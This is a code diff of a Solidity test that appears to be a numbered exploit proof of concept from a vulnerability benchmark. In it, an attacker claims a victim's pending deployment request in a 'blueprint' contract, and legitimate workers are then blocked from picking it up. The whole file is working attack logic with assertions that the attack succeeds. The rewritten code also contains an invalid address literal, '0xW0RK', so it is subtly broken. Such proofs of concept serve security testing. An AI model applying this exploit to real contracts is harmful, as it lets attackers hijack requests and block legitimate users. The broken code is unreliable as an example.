@@ -7,42 +7,45 @@ contract Exploit_446_L01_r1 is ExhibitHarness {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
 
-        address victim = address(0xBEEF);
-        address attacker = address(0xA77A);
-        address worker1 = address(0xB0B1);
-        address worker2 = address(0xB0B2);
+        address attacker = address(0xA77AC);
+        address victim = address(0xB0B);
+        address worker = address(0xW0RK);
 
-        _victim(victim);
         _attacker(attacker);
-        _protocol(address(blueprint));
 
-        bytes32 p1 = keccak256("project-1");
-        bytes32 p2 = keccak256("project-2");
-        bytes32 r1 = _createIssuedRequest(victim, p1, "proposal-1");
-        bytes32 r2 = _createIssuedRequest(victim, p2, "proposal-2");
+        bytes32 pid = keccak256("zero-value-deployment-request");
+        bytes32 req = _createRequest(victim, pid);
 
-        bytes4 sel = bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)"));
-
-        vm.startPrank(worker1);
-        bool okBefore = _probe("submitDeploymentRequest", address(blueprint), abi.encodeWithSelector(sel, p1, r1));
-        vm.stopPrank();
-        assertTrue(okBefore, "legitimate pickup before attack failed");
-
-        vm.prank(attacker);
-        bool accepted = blueprint.submitDeploymentRequest(p2, r2);
-        assertTrue(accepted, "attacker pickup failed");
-
-        vm.startPrank(worker2);
-        bool okAfter = _probe("submitDeploymentRequest", address(blueprint), abi.encodeWithSelector(sel, p2, r2));
-        vm.stopPrank();
-        assertFalse(okAfter, "legitimate worker still able to pick up after attacker claim");
+        _attackPickup(attacker, pid, req);
+        _assertWorkerBlocked(worker, pid, req);
     }
 
-    function _createIssuedRequest(address victim, bytes32 projectId, string memory proposal)
-        private
-        returns (bytes32 requestID)
-    {
+    function _createRequest(address victim, bytes32 pid) private returns (bytes32 req) {
         vm.prank(victim);
-        requestID = blueprint.createProjectIDAndDeploymentRequest(projectId, proposal, "https://example.com");
+        req = blueprint.createProjectIDAndDeploymentRequest(
+            pid,
+            "base64Proposal",
+            "https://server.example"
+        );
+    }
+
+    function _attackPickup(address attacker, bytes32 pid, bytes32 req) private {
+        bytes memory data = abi.encodeWithSignature(
+            "submitDeploymentRequest(bytes32,bytes32)",
+            pid,
+            req
+        );
+
+        bool ok = _bypass("attackerPicksUpIssuedDeploymentRequest", address(blueprint), data);
+        assertTrue(ok, "bypass failed");
+
+        (, address pickedBy) = blueprint.requestDeploymentStatus(req);
+        assertEq(pickedBy, attacker, "attacker did not pick up request");
+    }
+
+    function _assertWorkerBlocked(address worker, bytes32 pid, bytes32 req) private {
+        vm.prank(worker);
+        vm.expectRevert();
+        blueprint.submitDeploymentRequest(pid, req);
     }
 }
